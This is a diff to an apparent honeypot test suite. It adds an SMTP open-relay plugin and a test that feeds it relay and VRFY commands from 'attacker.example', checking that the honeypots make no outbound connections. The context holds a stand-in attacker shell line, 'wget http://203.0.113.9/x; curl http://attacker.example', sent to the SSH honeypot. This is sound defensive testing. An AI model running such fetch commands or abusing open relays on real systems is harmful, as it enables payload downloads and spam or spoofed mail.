@@ -131,6 +131,11 @@ async def test_remote_and_dns_honeypots_make_no_outbound_connections(
                     "settings": {"host_key_types": ["ed25519"], "failure_delay_seconds": 0},
                 },
                 {"plugin": "dns", "listen": loopback},
+                {
+                    "plugin": "smtp",
+                    "listen": loopback,
+                    "settings": {"open_relay": True, "failure_delay_seconds": 0},
+                },
             ]
         },
         base_dir=tmp_path,
@@ -182,6 +187,24 @@ async def test_remote_and_dns_honeypots_make_no_outbound_connections(
             await connection.run(
                 "wget http://203.0.113.9/x; curl http://attacker.example", check=False
             )
+
+        # SMTP: an open relay is asked to deliver mail and a message names hosts and URLs.
+        mail_reader, mail_writer = await asyncio.open_connection("127.0.0.1", ports["smtp"]["tcp"])
+        await mail_reader.readline()
+        for line in (
+            "EHLO attacker.example",
+            "MAIL FROM:<a@attacker.example>",
+            "RCPT TO:<victim@elsewhere.example>",
+            "DATA",
+            "Received: from mx.attacker.example\r\nSubject: x\r\n\r\nhttp://203.0.113.9/x\r\n.",
+            "VRFY victim@elsewhere.example",
+            "QUIT",
+        ):
+            mail_writer.write(line.encode() + b"\r\n")
+            await mail_writer.drain()
+        assert b"221" in await asyncio.wait_for(mail_reader.read(), 5)
+        mail_writer.close()
+        await mail_writer.wait_closed()
 
         # DNS: recursive queries for names outside the served zones.
         for name in (b"\x08attacker\x07example\x00", b"\x03www\x06google\x03com\x00"):
